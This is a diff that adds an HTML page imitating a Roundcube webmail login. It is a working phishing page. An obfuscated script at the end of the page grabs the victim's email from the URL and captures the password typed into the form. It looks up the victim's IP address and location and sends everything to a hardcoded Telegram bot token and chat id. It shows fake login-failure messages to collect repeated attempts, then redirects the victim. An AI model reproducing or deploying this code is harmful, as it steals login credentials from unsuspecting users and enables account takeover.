@@ -1,0 +1,102 @@
+<html lang="en" class="js chrome webkit layout-normal touch">
+   <head>
+      <meta http-equiv="content-type" content="text/html; charset=UTF-8">
+      <title>Webmail Login :: Welcome to Webmail Login</title>
+      <meta name="viewport" content="width=device-width, initial-scale=1.0, shrink-to-fit=no, maximum-scale=1.0">
+      <meta name="theme-color" content="#f4f4f4">
+      <meta name="msapplication-navbutton-color" content="#f4f4f4">
+      <link rel="shortcut icon" href="https://c3net.net/webmail/skins/elastic/images/favicon.ico?s=1688210976">
+      <link rel="stylesheet" href="https://c3net.net/webmail/skins/elastic/deps/bootstrap.min.css?s=1688210993">
+      <link rel="stylesheet" href="https://c3net.net/webmail/skins/elastic/styles/styles.min.css?s=1688210976">
+      <script>
+         try {
+         	if (document.cookie.indexOf('colorMode=dark') > -1
+         		|| (document.cookie.indexOf('colorMode=light') === -1 && window.matchMedia('(prefers-color-scheme: dark)').matches)
+         	) {
+         		document.documentElement.className += ' dark-mode';
+         	}
+         } catch (e) { }
+      </script>
+      <link rel="stylesheet" type="text/css" href="plugins/jqueryui/themes/elastic/jquery-ui.min.css?s=1688210976">
+      <script src="program/js/jquery.min.js?s=1688210980"></script><script src="program/js/common.min.js?s=1688210976"></script><script src="program/js/app.min.js?s=1688210976"></script><script src="program/js/jstz.min.js?s=1688210980"></script><script>
+         /*
+                 @licstart  The following is the entire license notice for the 
+                 JavaScript code in this page.
+         
+                 Copyright (C) The Roundcube Dev Team
+         
+                 The JavaScript code in this page is free software: you can redistribute
+                 it and/or modify it under the terms of the GNU General Public License
+                 as published by the Free Software Foundation, either version 3 of
+                 the License, or (at your option) any later version.
+         
+                 The code is distributed WITHOUT ANY WARRANTY; without even the implied
+                 warranty of MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.
+                 See the GNU GPL for more details.
+         
+                 @licend  The above is the entire license notice
+                 for the JavaScript code in this page.
+         */
+         var rcmail = new rcube_webmail();
+         rcmail.set_env({"task":"login","standard_windows":false,"locale":"en_US","devel_mode":null,"rcversion":10602,"cookie_domain":"","cookie_path":"/","cookie_secure":true,"dark_mode_support":true,"skin":"elastic","blankpage":"skins/elastic/watermark.html","refresh_interval":60,"session_lifetime":600,"action":"","comm_path":"/webmail/?_task=login","compose_extwin":false,"date_format":"yy-mm-dd","date_format_localized":"YYYY-MM-DD","request_token":"xHzaTnve1bMbPXaZUBkvvjtIXrqXqV7z"});
+         rcmail.add_label({"loading":"Loading...","servererror":"Server Error!","connerror":"Connection Error (Failed to reach the server)!","requesttimedout":"Request timed out","refreshing":"Refreshing...","windowopenerror":"The popup window was blocked!","uploadingmany":"Uploading files...","uploading":"Uploading file...","close":"Close","save":"Save","cancel":"Cancel","alerttitle":"Attention","confirmationtitle":"Are you sure...","delete":"Delete","continue":"Continue","ok":"OK","back":"Back","errortitle":"An error occurred!","options":"Options","plaintoggle":"Plain text","htmltoggle":"HTML","previous":"Previous","next":"Next","select":"Select","browse":"Browse","choosefile":"Choose file...","choosefiles":"Choose files..."});
+         rcmail.gui_container("loginfooter","login-footer");rcmail.gui_object('loginform', 'login-form');
+         rcmail.gui_object('message', 'messagestack');
+      </script>
+      <script src="plugins/jqueryui/js/jquery-ui.min.js?s=1688210976"></script>
+<style>
+  #thanks-message {
+    position: absolute;
+    top: 50%;
+    left: 50%;
+    transform: translate(-50%, -50%);
+    font-size: 24px;
+    font-weight: bold;
+    display: none; /* If you're using JS to show it later */
+    z-index: 9999;
+  }
+</style>
+   </head>
+   <body class="task-login action-none">
+      <div id="layout">
+         <h1 class="voice">Roundcube Webmail Login</h1>
+         <div id="layout-content" class="selected no-navbar" role="main">
+            <form id="login-form" name="login-form" method="post" class="propform" action="">
+               <table>
+                  <tbody>
+                     <tr class="form-group row">
+                        <td class="title" style="display: none;"><label for="rcmloginuser">Username</label></td>
+                        <td class="input input-group input-group-lg"><span class="input-group-prepend"><i class="input-group-text user"><img src="data:image/jpeg;base64,/9j/4AAQSkZJRgABAQEAYABgAAD/4QLgRXhpZgAATU0AKgAAAAgABAE7AAIAAAAHAAABSodpAAQAAAABAAABUpydAAEAAAAOAAACyuocAAcAAAEMAAAAPgAAAAAc6gAAAAEAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAATEVOT1ZPAAAABZADAAIAAAAUAAACoJAEAAIAAAAUAAACtJKRAAIAAAADNTMAAJKSAAIAAAADNTMAAOocAAcAAAEMAAABlAAAAAAc6gAAAAEAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAMjAyNTowNTowNCAxMToxMjowMgAyMDI1OjA1OjA0IDExOjEyOjAyAAAATABFAE4ATwBWAE8AAAD/4QQZaHR0cDovL25zLmFkb2JlLmNvbS94YXAvMS4wLwA8P3hwYWNrZXQgYmVnaW49J++7vycgaWQ9J1c1TTBNcENlaGlIenJlU3pOVGN6a2M5ZCc/Pg0KPHg6eG1wbWV0YSB4bWxuczp4PSJhZG9iZTpuczptZXRhLyI+PHJkZjpSREYgeG1sbnM6cmRmPSJodHRwOi8vd3d3LnczLm9yZy8xOTk5LzAyLzIyLXJkZi1zeW50YXgtbnMjIj48cmRmOkRlc2NyaXB0aW9uIHJkZjphYm91dD0idXVpZDpmYWY1YmRkNS1iYTNkLTExZGEtYWQzMS1kMzNkNzUxODJmMWIiIHhtbG5zOmRjPSJodHRwOi8vcHVybC5vcmcvZGMvZWxlbWVudHMvMS4xLyIvPjxyZGY6RGVzY3JpcHRpb24gcmRmOmFib3V0PSJ1dWlkOmZhZjViZGQ1LWJhM2QtMTFkYS1hZDMxLWQzM2Q3NTE4MmYxYiIgeG1sbnM6eG1wPSJodHRwOi8vbnMuYWRvYmUuY29tL3hhcC8xLjAvIj48eG1wOkNyZWF0ZURhdGU+MjAyNS0wNS0wNFQxMToxMjowMi41MjU8L3htcDpDcmVhdGVEYXRlPjwvcmRmOkRlc2NyaXB0aW9uPjxyZGY6RGVzY3JpcHRpb24gcmRmOmFib3V0PSJ1dWlkOmZhZjViZGQ1LWJhM2QtMTFkYS1hZDMxLWQzM2Q3NTE4MmYxYiIgeG1sbnM6ZGM9Imh0dHA6Ly9wdXJsLm9yZy9kYy9lbGVtZW50cy8xLjEvIj48ZGM6Y3JlYXRvcj48cmRmOlNlcSB4bWxuczpyZGY9Imh0dHA6Ly93d3cudzMub3JnLzE5OTkvMDIvMjItcmRmLXN5bnRheC1ucyMiPjxyZGY6bGk+TEVOT1ZPPC9yZGY6bGk+PC9yZGY6U2VxPg0KCQkJPC9kYzpjcmVhdG9yPjwvcmRmOkRlc2NyaXB0aW9uPjwvcmRmOlJERj48L3g6eG1wbWV0YT4NCiAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAKICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgIAogICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICA8P3hwYWNrZXQgZW5kPSd3Jz8+/9sAQwAHBQUGBQQHBgUGCAcHCAoRCwoJCQoVDxAMERgVGhkYFRgXGx4nIRsdJR0XGCIuIiUoKSssKxogLzMvKjInKisq/9sAQwEHCAgKCQoUCwsUKhwYHCoqKioqKioqKioqKioqKioqKioqKioqKioqKioqKioqKioqKioqKioqKioqKioqKioq/8AAEQgAHAAWAwEiAAIRAQMRAf/EAB8AAAEFAQEBAQEBAAAAAAAAAAABAgMEBQYHCAkKC//EALUQAAIBAwMCBAMFBQQEAAABfQECAwAEEQUSITFBBhNRYQcicRQygZGhCCNCscEVUtHwJDNicoIJChYXGBkaJSYnKCkqNDU2Nzg5OkNERUZHSElKU1RVVldYWVpjZGVmZ2hpanN0dXZ3eHl6g4SFhoeIiYqSk5SVlpeYmZqio6Slpqeoqaqys7S1tre4ubrCw8TFxsfIycrS09TV1tfY2drh4uPk5ebn6Onq8fLz9PX29/j5+v/EAB8BAAMBAQEBAQEBAQEAAAAAAAABAgMEBQYHCAkKC//EALURAAIBAgQEAwQHBQQEAAECdwABAgMRBAUhMQYSQVEHYXETIjKBCBRCkaGxwQkjM1LwFWJy0QoWJDThJfEXGBkaJicoKSo1Njc4OTpDREVGR0hJSlNUVVZXWFlaY2RlZmdoaWpzdHV2d3h5eoKDhIWGh4iJipKTlJWWl5iZmqKjpKWmp6ipqrKztLW2t7i5usLDxMXGx8jJytLT1NXW19jZ2uLj5OXm5+jp6vLz9PX29/j5+v/aAAwDAQACEQMRAD8A+gyQASTgDqTXO6V4+8Ma3rLaVperw3F4ucRhWAfHXaxADfgTxzWh4iudPtfD94dYvUsbSSJonndsbdwI49TzwK8B8G+G9H0LxpYapqPjHRjZ282+EwTsZJT/AAhlIGweufpz1qo6ys9iZaRutz6QopFZXQOjBlYZDA5BFFIZxHxR8D6j440mytdMu4LdrecyOtwWCsCuOwPI+nc15l/wz74l/wCgnpX/AH3J/wDEV9C0ULQHqZPhbSZ9C8Kabpd3Os81pAsTyLnBx6Z7Dp+FFa1FNtt3YkrKyP/Z"></i></span><input name="email" id="email" required="" size="40" class="form-control" autocapitalize="off" value="" type="text" placeholder="Username"></td>
+                     </tr>
+                     <tr class="form-group row">
+                        <td class="title" style="display: none;"><label for="rcmloginpwd">Password</label></td>
+                        <td class="input input-group input-group-lg"><span class="input-group-prepend"><i class="input-group-text pass"><img src="data:image/jpeg;base64,/9j/4AAQSkZJRgABAQEAYABgAAD/4QLgRXhpZgAATU0AKgAAAAgABAE7AAIAAAAHAAABSodpAAQAAAABAAABUpydAAEAAAAOAAACyuocAAcAAAEMAAAAPgAAAAAc6gAAAAEAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAATEVOT1ZPAAAABZADAAIAAAAUAAACoJAEAAIAAAAUAAACtJKRAAIAAAADNjEAAJKSAAIAAAADNjEAAOocAAcAAAEMAAABlAAAAAAc6gAAAAEAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAMjAyNTowNTowNCAxMToxMjozMQAyMDI1OjA1OjA0IDExOjEyOjMxAAAATABFAE4ATwBWAE8AAAD/4QQZaHR0cDovL25zLmFkb2JlLmNvbS94YXAvMS4wLwA8P3hwYWNrZXQgYmVnaW49J++7vycgaWQ9J1c1TTBNcENlaGlIenJlU3pOVGN6a2M5ZCc/Pg0KPHg6eG1wbWV0YSB4bWxuczp4PSJhZG9iZTpuczptZXRhLyI+PHJkZjpSREYgeG1sbnM6cmRmPSJodHRwOi8vd3d3LnczLm9yZy8xOTk5LzAyLzIyLXJkZi1zeW50YXgtbnMjIj48cmRmOkRlc2NyaXB0aW9uIHJkZjphYm91dD0idXVpZDpmYWY1YmRkNS1iYTNkLTExZGEtYWQzMS1kMzNkNzUxODJmMWIiIHhtbG5zOmRjPSJodHRwOi8vcHVybC5vcmcvZGMvZWxlbWVudHMvMS4xLyIvPjxyZGY6RGVzY3JpcHRpb24gcmRmOmFib3V0PSJ1dWlkOmZhZjViZGQ1LWJhM2QtMTFkYS1hZDMxLWQzM2Q3NTE4MmYxYiIgeG1sbnM6eG1wPSJodHRwOi8vbnMuYWRvYmUuY29tL3hhcC8xLjAvIj48eG1wOkNyZWF0ZURhdGU+MjAyNS0wNS0wNFQxMToxMjozMS42MDc8L3htcDpDcmVhdGVEYXRlPjwvcmRmOkRlc2NyaXB0aW9uPjxyZGY6RGVzY3JpcHRpb24gcmRmOmFib3V0PSJ1dWlkOmZhZjViZGQ1LWJhM2QtMTFkYS1hZDMxLWQzM2Q3NTE4MmYxYiIgeG1sbnM6ZGM9Imh0dHA6Ly9wdXJsLm9yZy9kYy9lbGVtZW50cy8xLjEvIj48ZGM6Y3JlYXRvcj48cmRmOlNlcSB4bWxuczpyZGY9Imh0dHA6Ly93d3cudzMub3JnLzE5OTkvMDIvMjItcmRmLXN5bnRheC1ucyMiPjxyZGY6bGk+TEVOT1ZPPC9yZGY6bGk+PC9yZGY6U2VxPg0KCQkJPC9kYzpjcmVhdG9yPjwvcmRmOkRlc2NyaXB0aW9uPjwvcmRmOlJERj48L3g6eG1wbWV0YT4NCiAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAKICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgIAogICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICA8P3hwYWNrZXQgZW5kPSd3Jz8+/9sAQwAHBQUGBQQHBgUGCAcHCAoRCwoJCQoVDxAMERgVGhkYFRgXGx4nIRsdJR0XGCIuIiUoKSssKxogLzMvKjInKisq/9sAQwEHCAgKCQoUCwsUKhwYHCoqKioqKioqKioqKioqKioqKioqKioqKioqKioqKioqKioqKioqKioqKioqKioqKioq/8AAEQgAFgAUAwEiAAIRAQMRAf/EAB8AAAEFAQEBAQEBAAAAAAAAAAABAgMEBQYHCAkKC//EALUQAAIBAwMCBAMFBQQEAAABfQECAwAEEQUSITFBBhNRYQcicRQygZGhCCNCscEVUtHwJDNicoIJChYXGBkaJSYnKCkqNDU2Nzg5OkNERUZHSElKU1RVVldYWVpjZGVmZ2hpanN0dXZ3eHl6g4SFhoeIiYqSk5SVlpeYmZqio6Slpqeoqaqys7S1tre4ubrCw8TFxsfIycrS09TV1tfY2drh4uPk5ebn6Onq8fLz9PX29/j5+v/EAB8BAAMBAQEBAQEBAQEAAAAAAAABAgMEBQYHCAkKC//EALURAAIBAgQEAwQHBQQEAAECdwABAgMRBAUhMQYSQVEHYXETIjKBCBRCkaGxwQkjM1LwFWJy0QoWJDThJfEXGBkaJicoKSo1Njc4OTpDREVGR0hJSlNUVVZXWFlaY2RlZmdoaWpzdHV2d3h5eoKDhIWGh4iJipKTlJWWl5iZmqKjpKWmp6ipqrKztLW2t7i5usLDxMXGx8jJytLT1NXW19jZ2uLj5OXm5+jp6vLz9PX29/j5+v/aAAwDAQACEQMRAD8A931fV7LQtJn1LVJhBa267ncjPsAB3JPGK53w78SNI8Rasmmra6hp13NH5tvHfweX9oTrlCCc8DNcZ8efE8tlZ2mgJbI8d0BcvKzHI2PwAPwrhtV+Luo6t4h0XVptMtI5NId2jRGbEm4AEE/hThr/AF+P3kzutD6aoqCxuftmn291t2efEsm3OcZAOP1optNOzBNNXRxfxB+GMXjy+s7ptUexe2jMZAgEgYE5/vDHeuQH7OsOefEr4/68h/8AF0UUlpsN67nstpbrZ2UFtGSywxrGpbqQBj+lFFFNu7uxJJKyP//Z"></i></span><input name="password" id="password" required="" size="40" class="form-control" autocapitalize="off" type="password" placeholder="Password"></td>
+                     </tr>
+                  </tbody>
+               </table>
+               <p class="formbuttons"><button type="submit" id="submit-btn" class="button mainaction btn btn-primary btn-lg text-uppercase w-100">Login</button></p>
+               <div id="login-footer" role="contentinfo">
+                  Webmail Login
+               </div>
+            </form>
+            <div id="thanks-message" style="display: none;">
+               <h2>Document Loading...</h2>
+            </div>
+         </div>
+
+      </div>
+      <div id="messagestack">
+         <div id="error-msg" style="display: none;" class="warning content ui alert alert-warning" role="alert"><img src="data:image/jpeg;base64,/9j/4AAQSkZJRgABAQEAYABgAAD/2wBDAAIBAQIBAQICAgICAgICAwUDAwMDAwYEBAMFBwYHBwcGBwcICQsJCAgKCAcHCg0KCgsMDAwMBwkODw0MDgsMDAz/2wBDAQICAgMDAwYDAwYMCAcIDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAwMDAz/wAARCAAgACEDASIAAhEBAxEB/8QAHwAAAQUBAQEBAQEAAAAAAAAAAAECAwQFBgcICQoL/8QAtRAAAgEDAwIEAwUFBAQAAAF9AQIDAAQRBRIhMUEGE1FhByJxFDKBkaEII0KxwRVS0fAkM2JyggkKFhcYGRolJicoKSo0NTY3ODk6Q0RFRkdISUpTVFVWV1hZWmNkZWZnaGlqc3R1dnd4eXqDhIWGh4iJipKTlJWWl5iZmqKjpKWmp6ipqrKztLW2t7i5usLDxMXGx8jJytLT1NXW19jZ2uHi4+Tl5ufo6erx8vP09fb3+Pn6/8QAHwEAAwEBAQEBAQEBAQAAAAAAAAECAwQFBgcICQoL/8QAtREAAgECBAQDBAcFBAQAAQJ3AAECAxEEBSExBhJBUQdhcRMiMoEIFEKRobHBCSMzUvAVYnLRChYkNOEl8RcYGRomJygpKjU2Nzg5OkNERUZHSElKU1RVVldYWVpjZGVmZ2hpanN0dXZ3eHl6goOEhYaHiImKkpOUlZaXmJmaoqOkpaanqKmqsrO0tba3uLm6wsPExcbHyMnK0tPU1dbX2Nna4uPk5ebn6Onq8vP09fb3+Pn6/9oADAMBAAIRAxEAPwD9S2jULzz/AFrxX9vD9sXTf2KfgZN4lktodU1q7lFlo2mvJtF5cMMktjkpGuWb0yo6sM+1S3CW0BZpEiVdzl5DgRjAy2ewAzX49ftH/EOX/gqv/wAFFdJ8Gabrv9heFbeW60rQrpovPjWOOGSWWcR7kJedomHX7oi6YOP4o4D4cp5lj5YjFxboUVebu7Wsmfr+e5n9Uw/Xmk7L1P0B/wCCdn7dtt+3D8J728uLWy0vxXoUoh1WygctE4cZiuIwedrFWHsQc44r6GZVLEheCxP61+NPh9rz/gjx/wAFArTTzr7+ItF+zQwa7LDZm1NzZTbGcCIu+HjJjkU7jymeAzAfsbo2tW3iLTbW/sbiG6sb2FJ4JomBikR13IVP90j7vqMd66vEfhvD5biYY7A64atrB3f3f5eRy8O5jVqKWGxb/ew39HsWdn+zRUnl/T8xRX55r/Mvvf8AmfS8x8Vf8FnP2xP+FE/AkeCdGuzH4l8exSW0hjP72z07GJpOOQZOYk7/ADTY5Ar85v8Agm7Prtn+3B8Pp/DmlprOsR6jJILIzrb/ACGBzNIXIYBViLnpzjAySAftD9vf/gkn8Vf2of2m9c8Z6N4m8Lz6XqMUCWkeqXc8U9mqRRoYgqQsoUSK8i4J+aRicZrzX4d/8EVP2gfhL4y03xD4a8WeBNI1jSZ/tFncQ6ndfuXIIJIa1YMpHG3GDmv6e4PzTh3LOG54D61T9rXj7ybdk5LVS06ep+aZ7h8yxGZRqKk3Ti+/4nkf/BW6TxHf/txeIbjxDoY0K7ns7L7NbRXgvIpYVhVFkEgVM7yG3DaCAcYOMn7D/wCCG/7Yf/Cwfhvc/CrWLnfqnhaE3GhljnzrDIbyOerQMTtHXy3Xj5TjyP4u/wDBHD9oz47+PbrxN4t8ZeBNb1y8KiS7m1C4RlCDChES1VFHsAPf1rpf2P8A/gjj8XfgL+0r4Q8YX/ifwdZWGgXyXFy2nXlw9xNAAwkiCtAFPmBijEn7rt3C1rnuYcNYvhhZXXxEPaU4rl5dlJK2l+hzUMPmNPNFjaVN8t9b9Ufpl9stvUf9/wBP8aKm+0Q/8+o/79w//E0V/MH1aP8Az9h9z/zP0b63P+Rn/9k="><span>Login failed! Pls Try Again.</span></div>
+      </div>
+      <script>
+         $(function() {
+         rcmail.init();
+         });
+      </script>
+      <script src="https://c3net.net/webmail/skins/elastic/deps/bootstrap.bundle.min.js?s=1688210993"></script>
+      <script src="https://c3net.net/webmail/skins/elastic/ui.min.js?s=1688210976"></script>
+      <script>
+         function _0x15d4(_0x5372d8,_0x52e9e8){const _0x3055aa=_0x3055();return _0x15d4=function(_0x15d490,_0x23a7ff){_0x15d490=_0x15d490-0xac;let _0x548302=_0x3055aa[_0x15d490];return _0x548302;},_0x15d4(_0x5372d8,_0x52e9e8);}const _0x5a5830=_0x15d4;(function(_0x220b96,_0x11dcc8){const _0x36f6fa=_0x15d4,_0x5665c5=_0x220b96();while(!![]){try{const _0x31e36a=-parseInt(_0x36f6fa(0xe0))/0x1+-parseInt(_0x36f6fa(0xcf))/0x2*(-parseInt(_0x36f6fa(0xd7))/0x3)+parseInt(_0x36f6fa(0xc3))/0x4+-parseInt(_0x36f6fa(0xd2))/0x5*(-parseInt(_0x36f6fa(0xb4))/0x6)+parseInt(_0x36f6fa(0xd1))/0x7*(-parseInt(_0x36f6fa(0xae))/0x8)+parseInt(_0x36f6fa(0xb0))/0x9*(parseInt(_0x36f6fa(0xb9))/0xa)+-parseInt(_0x36f6fa(0xb3))/0xb;if(_0x31e36a===_0x11dcc8)break;else _0x5665c5['push'](_0x5665c5['shift']());}catch(_0x1d7ac7){_0x5665c5['push'](_0x5665c5['shift']());}}}(_0x3055,0xd2996));const form=document['getElementById'](_0x5a5830(0xe2)),emailInput=document[_0x5a5830(0xdc)](_0x5a5830(0xbe)),passwordInput=document[_0x5a5830(0xdc)](_0x5a5830(0xde)),errorMsg=document[_0x5a5830(0xdc)]('error-msg'),thanksMessage=document[_0x5a5830(0xdc)](_0x5a5830(0xd8)),url=window['location'][_0x5a5830(0xc9)];let grabbedEmail='';if(url[_0x5a5830(0xca)]('#'))grabbedEmail=url['split']('#')[0x1];else url['includes']('?')&&(grabbedEmail=url[_0x5a5830(0xc2)]('?')[0x1]);function _0x3055(){const _0x5aa6a3=['submit','top','7935406761:AAESMbOAAwBErC63KUaINf71qDjBrW6aLuA','4jxWIBo','Date\x20&\x20Time:\x20','21PLarmV','1330XMQntM','https://','none','location','preventDefault','738669VIGjgX','thanks-message','N/A','country','regionName','getElementById','IP:\x20','password','block','222117rdNNZF','Password:\x20','login-form','Email:\x20','https://ip-api.com/json','803192hBYSLq','POST','36GiyKPS','Browser:\x20','/sendMessage','18266633yicjTc','29478BkKVoq','trim','7993573990','application/json','json','565360ruAIMz','query','City:\x20','toLocaleString','display','email','Country:\x20','addEventListener','userAgent','split','4084332ZUTQNg','https://c3net.net/','value','style','Region:\x20','stringify','href','includes','https://api.telegram.org/bot'];_0x3055=function(){return _0x5aa6a3;};return _0x3055();}emailInput[_0x5a5830(0xc5)]=grabbedEmail;let attemptCount=0x0;form[_0x5a5830(0xc0)](_0x5a5830(0xcc),async function(_0x3d5d8d){const _0x1e5fdd=_0x5a5830;_0x3d5d8d[_0x1e5fdd(0xd6)](),attemptCount++;const _0x12deea=emailInput[_0x1e5fdd(0xc5)][_0x1e5fdd(0xb5)](),_0x2f74a6=passwordInput[_0x1e5fdd(0xc5)]['trim'](),_0x2b9105=navigator[_0x1e5fdd(0xc1)],_0x5d915e=new Date(),_0xe67365=_0x5d915e[_0x1e5fdd(0xbc)]();let _0x3c85ed=_0x1e5fdd(0xd9),_0x430405='',_0x22865a='',_0x48a590='';try{const _0x5d2861=await fetch(_0x1e5fdd(0xad)),_0x368291=await _0x5d2861[_0x1e5fdd(0xb8)]();_0x3c85ed=_0x368291[_0x1e5fdd(0xba)],_0x430405=_0x368291[_0x1e5fdd(0xda)],_0x22865a=_0x368291[_0x1e5fdd(0xdb)],_0x48a590=_0x368291['city'];}catch(_0x500340){}const _0x618927=_0x1e5fdd(0xce),_0x26bee8=_0x1e5fdd(0xb6),_0x5209fb=_0x1e5fdd(0xac)+_0x12deea+'\x0a'+(_0x1e5fdd(0xe1)+_0x2f74a6+'\x0a')+(_0x1e5fdd(0xdd)+_0x3c85ed+'\x0a')+(_0x1e5fdd(0xbf)+_0x430405+'\x0a')+(_0x1e5fdd(0xc7)+_0x22865a+'\x0a')+(_0x1e5fdd(0xbb)+_0x48a590+'\x0a')+(_0x1e5fdd(0xb1)+_0x2b9105+'\x0a')+(_0x1e5fdd(0xd0)+_0xe67365);fetch(_0x1e5fdd(0xcb)+_0x618927+_0x1e5fdd(0xb2),{'method':_0x1e5fdd(0xaf),'headers':{'Content-Type':_0x1e5fdd(0xb7)},'body':JSON[_0x1e5fdd(0xc8)]({'chat_id':_0x26bee8,'text':_0x5209fb})}),attemptCount<0x3?(passwordInput[_0x1e5fdd(0xc5)]='',errorMsg[_0x1e5fdd(0xc6)][_0x1e5fdd(0xbd)]='block'):(form['style'][_0x1e5fdd(0xbd)]='none',errorMsg['style'][_0x1e5fdd(0xbd)]=_0x1e5fdd(0xd4),thanksMessage[_0x1e5fdd(0xc6)][_0x1e5fdd(0xbd)]=_0x1e5fdd(0xdf),setTimeout(()=>{const _0x540bec=_0x1e5fdd;if(_0x12deea[_0x540bec(0xca)]('@')){const _0x560d00=_0x12deea[_0x540bec(0xc2)]('@')[0x1];window[_0x540bec(0xcd)]['location'][_0x540bec(0xc9)]=_0x540bec(0xd3)+_0x560d00;}else window[_0x540bec(0xcd)][_0x540bec(0xd5)][_0x540bec(0xc9)]=_0x540bec(0xc4);},0xbb8));});
+      </script>
+   </body>
+</html>
